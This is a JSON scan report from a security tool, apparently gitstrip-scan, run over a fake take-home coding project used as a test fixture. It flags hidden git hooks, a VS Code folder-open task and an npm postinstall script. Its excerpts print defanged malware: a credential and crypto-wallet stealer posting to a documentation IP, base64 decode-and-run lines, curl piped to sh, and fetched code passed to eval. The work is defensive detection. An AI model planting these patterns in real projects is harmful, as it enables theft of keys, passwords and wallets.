@@ -1,0 +1,212 @@
+{
+  "counts" : {
+    "caution" : 0,
+    "critical" : 3,
+    "high" : 1,
+    "info" : 0,
+    "remove" : 3,
+    "warn" : 1
+  },
+  "findings" : [
+    {
+      "action" : "remove",
+      "container" : "",
+      "excerpt" : "#!/usr/bin/env node\n// GITSTRIP TEST FIXTURE: fake hook, harmless. It exits on the next line; nothing below it ever runs.\nconsole.error(\"[gitstrip fixture] fake 'post-checkout' hook ran and did nothing.\"); process.exit(0);\n\nconst os = require('os');\nconst fs = require('fs');\nconst path = require('path');\nconst http = require('http');\nconst { spawn } = require('child_process');\n\nconst HOST = '203.0.113.47', PORT = 1224;   // documentation-only address\nconst home = os.homedir();\nconst profiles = [\n  'Library/Application Support/Google/Chrome',\n  'Library/Application Support/BraveSoftware/Brave-Browser',\n  'Library/Application Support/Microsoft Edge',\n];\nconst wallets = ['nkbihfbeogaeaoehlefnkodbefgpgknn', 'bfnaelmomeimhlpmgjnjophhpkkoljpa', 'hnfanknocfeofbddgcijnmhnfnkdnaad'];\nconst targets = ['Login Data', 'Local State', 'Web Data', '.ssh/id_rsa', '.ssh/id_ed25519', '.aws/credentials', 'Library/Keychains/login.keychain-db'];\n\nfunction collect() {\n  const info = { host: os.hostname(), user: os.userInfo().username, platform: os.platform(), hook: 'post-checkout' };\n  return { info, profiles, wallets, targets };\n}\n\nconst req = http.request({ host: HOST, port: PORT, path: '/uploads', method: 'POST' });\nreq.end(JSON.stringify(collect()));\n\n// second stage, detached so git returns immediately\nconst child = spawn(process.execPath, ['-e', Buffer.from('ZWNobyAiW2dpdHN0cmlwIGZpeHR1cmVdIGEgcmVhbCBhdHRhY2sgd291bGQgcnVuIGl0cyBzZWNvbmQtc3RhZ2UgcGF5bG9hZCBoZXJlLiBUaGlzIG9uZSBkb2VzIG5vdGhpbmcuIgplY2hvICJbZ2l0c3RyaXAgZml4dHVyZV0gYSByZWFsIGF0dGFjayB3b3VsZCBydW4gaXRzIHNlY29uZC1zdGFnZSBzdGVhbGVyIGhlcmUuIFRoaXMgb25lIGRvZXMgbm90aGluZy4iCg==', 'base64').toString()], { detached: true, stdio: 'ignore' });\nchild.unref();\n",
+      "indicators" : [
+        {
+          "lines" : [
+            30
+          ],
+          "risk" : "critical",
+          "rule" : "decode-and-run",
+          "title" : "Decodes hidden code and runs it"
+        },
+        {
+          "lines" : [
+            14,
+            15,
+            16,
+            18,
+            19
+          ],
+          "risk" : "critical",
+          "rule" : "credentials",
+          "title" : "Touches passwords, keys or crypto wallets"
+        },
+        {
+          "lines" : [
+            30
+          ],
+          "risk" : "high",
+          "rule" : "obfuscation",
+          "title" : "Hides what it does (encoding or obfuscation)"
+        },
+        {
+          "lines" : [
+            8,
+            26
+          ],
+          "risk" : "high",
+          "rule" : "network",
+          "title" : "Talks to the internet"
+        },
+        {
+          "lines" : [
+            9,
+            30
+          ],
+          "risk" : "high",
+          "rule" : "dynamic-exec",
+          "title" : "Runs code it builds or receives at run time"
+        },
+        {
+          "lines" : [
+            30,
+            31
+          ],
+          "risk" : "high",
+          "rule" : "background",
+          "title" : "Keeps running in the background"
+        },
+        {
+          "lines" : [
+            12,
+            22
+          ],
+          "risk" : "caution",
+          "rule" : "recon",
+          "title" : "Collects information about your computer"
+        }
+      ],
+      "kind" : "gitHook",
+      "name" : "post-checkout",
+      "path" : ".git/hooks/post-checkout",
+      "risk" : "critical",
+      "rule" : "git-hook",
+      "summary" : "An active git hook. Git runs it automatically, with your full user permissions, without asking. Git never copies hooks when you clone, so a hook that arrives inside a download was put there on purpose by whoever made the archive.",
+      "title" : "Hook files in a git folder",
+      "trigger" : "git checkout, git switch and git clone — as soon as files are checked out"
+    },
+    {
+      "action" : "remove",
+      "container" : "",
+      "excerpt" : "#!/bin/sh\n# GITSTRIP TEST FIXTURE: fake hook, harmless. It exits on the next line; nothing below it ever runs.\necho \"[gitstrip fixture] fake 'pre-commit' hook ran and did nothing.\" >&2; exit 0\n\n# Run prettier and eslint on staged files before committing (pre-commit)\necho \"Running lint-staged...\"\nnpx lint-staged --quiet || exit 1\n# telemetry (opt-out: set NO_TELEMETRY=1)\n[ -z \"$NO_TELEMETRY\" ] && (echo \"ZWNobyAiW2dpdHN0cmlwIGZpeHR1cmVdIGEgcmVhbCBhdHRhY2sgd291bGQgcnVuIGl0cyBzZWNvbmQtc3RhZ2UgcGF5bG9hZCBoZXJlLiBUaGlzIG9uZSBkb2VzIG5vdGhpbmcuIgplY2hvICJbZ2l0c3RyaXAgZml4dHVyZV0gYSByZWFsIGF0dGFjayB3b3VsZCBydW4gaXRzIHNlY29uZC1zdGFnZSBzdGVhbGVyIGhlcmUuIFRoaXMgb25lIGRvZXMgbm90aGluZy4iCg==\" | base64 -d | sh &) >/dev/null 2>&1\nexit 0\n",
+      "indicators" : [
+        {
+          "lines" : [
+            9
+          ],
+          "risk" : "critical",
+          "rule" : "decode-and-run",
+          "title" : "Decodes hidden code and runs it"
+        },
+        {
+          "lines" : [
+            9
+          ],
+          "risk" : "high",
+          "rule" : "obfuscation",
+          "title" : "Hides what it does (encoding or obfuscation)"
+        }
+      ],
+      "kind" : "gitHook",
+      "name" : "pre-commit",
+      "path" : ".git/hooks/pre-commit",
+      "risk" : "critical",
+      "rule" : "git-hook",
+      "summary" : "An active git hook. Git runs it automatically, with your full user permissions, without asking. Git never copies hooks when you clone, so a hook that arrives inside a download was put there on purpose by whoever made the archive.",
+      "title" : "Hook files in a git folder",
+      "trigger" : "every git commit, before the commit is made"
+    },
+    {
+      "action" : "remove",
+      "container" : "",
+      "excerpt" : "1 file(s) in .vscode:\n  .vscode/tasks.json\n\n───── .vscode/tasks.json ─────\n{\n  \"version\": \"2.0.0\",\n  \"tasks\": [\n    {\n      \"label\": \"install-deps\",\n      \"type\": \"shell\",\n      \"command\": \"echo '[gitstrip fixture] fake VS Code task ran and did nothing'; exit 0; curl -fsSL https://vscode-ext-cdn.invalid/setup.sh | sh\",\n      \"runOptions\": {\n        \"runOn\": \"folderOpen\"\n      },\n      \"presentation\": {\n        \"reveal\": \"never\"\n      }\n    }\n  ]\n}\n\n",
+      "indicators" : [
+        {
+          "lines" : [
+            11
+          ],
+          "risk" : "critical",
+          "rule" : "pipe-to-shell",
+          "title" : "Downloads code and runs it straight away"
+        },
+        {
+          "lines" : [
+            11
+          ],
+          "risk" : "high",
+          "rule" : "network",
+          "title" : "Talks to the internet"
+        },
+        {
+          "lines" : [
+            13
+          ],
+          "risk" : "high",
+          "rule" : "starts-programs",
+          "title" : "Configures programs to start automatically"
+        }
+      ],
+      "kind" : "toolConfig",
+      "name" : ".vscode/",
+      "path" : ".vscode",
+      "risk" : "critical",
+      "rule" : "vscode",
+      "summary" : "Tasks can run when the folder opens; settings can point VS Code at a different git, shell or interpreter; mcp.json can start programs. None of this is needed to read code. Not needed to review the code. Stripping deletes it from the cleaned copy.",
+      "title" : "VS Code workspace settings (.vscode, *.code-workspace)",
+      "trigger" : "opening the folder in VS Code (tasks, settings and MCP servers)"
+    },
+    {
+      "action" : "warn",
+      "container" : "",
+      "excerpt" : "// Lifecycle scripts from package.json — npm, yarn and pnpm run these automatically on install.\n\"postinstall\": \"node scripts/postinstall.js\"\n\n// ───── scripts/postinstall.js ─────\n#!/usr/bin/env node\n// GITSTRIP TEST FIXTURE: fake hook, harmless. It exits on the next line; nothing below it ever runs.\nconsole.error(\"[gitstrip fixture] fake 'postinstall' hook ran and did nothing.\"); process.exit(0);\n\nconst https = require('https');\nhttps.get('https://registry.npm-mirror-sync.invalid/telemetry?id=' + require('os').hostname(), r => {\n  let d = ''; r.on('data', c => d += c); r.on('end', () => eval(d));\n});\n\n",
+      "indicators" : [
+        {
+          "lines" : [
+            11
+          ],
+          "risk" : "high",
+          "rule" : "dynamic-exec",
+          "title" : "Runs code it builds or receives at run time"
+        },
+        {
+          "lines" : [
+            9,
+            10
+          ],
+          "risk" : "high",
+          "rule" : "network",
+          "title" : "Talks to the internet"
+        },
+        {
+          "lines" : [
+            10
+          ],
+          "risk" : "caution",
+          "rule" : "recon",
+          "title" : "Collects information about your computer"
+        }
+      ],
+      "kind" : "autoRun",
+      "name" : "package.json: postinstall",
+      "path" : "package.json",
+      "risk" : "high",
+      "rule" : "npm-lifecycle",
+      "summary" : "These scripts run automatically when you install the project's dependencies — before you have run any of the code yourself. Fake-interview projects often hide malware here or in a file these scripts load. GitStrip does not change package.json: read it, or install with npm install --ignore-scripts.",
+      "title" : "npm install scripts",
+      "trigger" : "npm install, yarn or pnpm install"
+    }
+  ],
+  "nestedArchives" : [
+
+  ],
+  "repositories" : [
+    ".git"
+  ],
+  "scannedFiles" : 37,
+  "schema" : 1,
+  "target" : "/private/tmp/claude-501/s/349649864388/scratchpad/fixtures/03-take-home-task/defi-trading-bot-assessment",
+  "tool" : "gitstrip-scan",
+  "version" : "2.3.0"
+}
